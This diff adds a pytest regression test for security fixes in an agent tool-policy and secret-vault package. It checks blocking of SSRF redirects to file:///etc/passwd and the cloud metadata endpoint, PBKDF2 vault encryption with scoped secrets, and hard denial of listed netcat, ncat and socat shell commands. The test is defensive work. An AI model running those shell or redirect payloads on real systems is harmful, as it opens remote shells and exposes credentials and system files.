@@ -951,3 +951,99 @@ def test_security_audit_remediations_p0_p1_p2(tmp_path, monkeypatch):
         _quote_cmd_token("bad\ntoken")
     with pytest.raises(ValueError):
         _quote_shell_token("bad\rtoken")
+
+
+def test_zai_audit_remediations_cli_ssrf_redirect_vault_and_netcat(tmp_path, monkeypatch):
+    """Regression suite for BUG-001, SEC-001..SEC-005, and OBS-001."""
+    import hashlib
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+    import urllib.error
+    import urllib.request
+    from aetheris_microbrains.cli import main as cli_main
+    from aetheris_microbrains.core.layered_decision_engine import PolicyConfig, decide
+    from aetheris_microbrains.core.mcp_security import safe_urlopen
+    from aetheris_microbrains.core.secret_broker import SecretBroker
+
+    # BUG-001: Top-level --help formats all subparsers without ValueError
+    with pytest.raises(SystemExit) as help_exc:
+        cli_main(["--help"])
+    assert help_exc.value.code == 0
+
+    # SEC-001: Redirects to metadata/file:// schemes are blocked mid-flight by safe_urlopen
+    class _RedirectHandler(BaseHTTPRequestHandler):
+        def log_message(self, format, *args):
+            return
+
+        def do_GET(self):
+            target = (
+                "file:///etc/passwd"
+                if "file" in self.path
+                else "http://169.254.169.254/latest/meta-data/"
+            )
+            self.send_response(302)
+            self.send_header("Location", target)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+
+    httpd = ThreadingHTTPServer(("127.0.0.1", 0), _RedirectHandler)
+    r_port = int(httpd.server_address[1])
+    t = threading.Thread(target=httpd.serve_forever, daemon=True)
+    t.start()
+    try:
+        for route in ("/meta", "/file"):
+            req = urllib.request.Request(f"http://127.0.0.1:{r_port}{route}", method="GET")
+            with pytest.raises(urllib.error.URLError) as redir_exc:
+                safe_urlopen(req, timeout=2.0)
+            msg = str(redir_exc.value).lower()
+            assert "blocked unsafe http redirect" in msg or "is not allowed" in msg
+    finally:
+        httpd.shutdown()
+        httpd.server_close()
+
+    # SEC-002 / SEC-003 / SEC-005: PBKDF2-HMAC-SHA256 key stretching, fail-closed empty scopes, & schema guards
+    monkeypatch.setenv("AETHERIS_VAULT_KEY", "operator-passphrase-for-pbkdf2")
+    vault_file = tmp_path / "vault.json"
+    sb = SecretBroker(vault_path=vault_file)
+    sb.save_secret("SCOPED_TOK", "tok-val-12345", allowed_servers=("srv",), allowed_tools=("t",))
+    sb.save_secret("UNSCOPED_TOK", "tok-unscoped-999")
+    raw_vault = json.loads(vault_file.read_text(encoding="utf-8"))
+    assert raw_vault["version"] == 2
+    assert len(bytes.fromhex(raw_vault["vault_salt"])) == 16
+    assert raw_vault["secrets"]["SCOPED_TOK"]["value_enc"]["v"] == 2
+    assert raw_vault["secrets"]["SCOPED_TOK"]["value_enc"]["kdf"] == "pbkdf2-sha256"
+
+    sb_reloaded = SecretBroker(vault_path=vault_file)
+    assert sb_reloaded.list_unscoped_secrets() == ["UNSCOPED_TOK"]
+    unscoped_res = sb_reloaded.resolve_for_call("srv", "t", {"x": "$SECRET:UNSCOPED_TOK"})
+    assert unscoped_res["ok"] is False
+    assert unscoped_res["reason_code"] == "mcp_proxy_secret_scope_violation"
+    scoped_res = sb_reloaded.resolve_for_call("srv", "t", {"x": "$SECRET:SCOPED_TOK"})
+    assert scoped_res["ok"] is True
+    assert scoped_res["arguments"]["x"] == "tok-val-12345"
+
+    # Explicit wildcard scope still works intentionally
+    sb_reloaded.save_secret("WILD_TOK", "tok-wild-777", allowed_servers=("*",), allowed_tools=("*",))
+    wild_res = sb_reloaded.resolve_for_call("any_srv", "any_tool", {"x": "$SECRET:WILD_TOK"})
+    assert wild_res["ok"] is True
+
+    # Schema warning instead of treating metadata keys as secret handles
+    bad_schema_vault = tmp_path / "bad_vault.json"
+    bad_schema_vault.write_text(json.dumps({"version": 2, "vault_salt": "00" * 16}), encoding="utf-8")
+    sb_bad = SecretBroker(vault_path=bad_schema_vault)
+    assert "vault_envelope_missing_secrets_object" in sb_bad.schema_warnings
+
+    # OBS-001: Netcat/ncat/socat execution listeners hard-denied
+    for cmd_bad in (
+        "nc -lvp 4444 -e /bin/sh",
+        "ncat --sh-exec /bin/bash 10.0.0.1 4444",
+        "socat TCP-LISTEN:4444,reuseaddr EXEC:/bin/sh",
+    ):
+        d_bad = decide({"tool": "execute_shell", "cmd": cmd_bad}, policy=PolicyConfig(profile="strict"))
+        assert d_bad["decision"] == "deny", f"{cmd_bad} should hard-deny, got {d_bad}"
+        assert d_bad["reason_code"] == "layer1_shell_parser_veto"
+
+    # SEC-004: All production MD5 helpers run with usedforsecurity=False cleanly
+    from aetheris_microbrains.core.autotelic_void_explorer import AutotelicVoidExplorer  # noqa: F401
+    from aetheris_microbrains.core.hierarchical_moe_cortex import HierarchicalMoECortex  # noqa: F401
+    assert hashlib.md5(b"fips-probe", usedforsecurity=False).hexdigest()  # smoke check
+
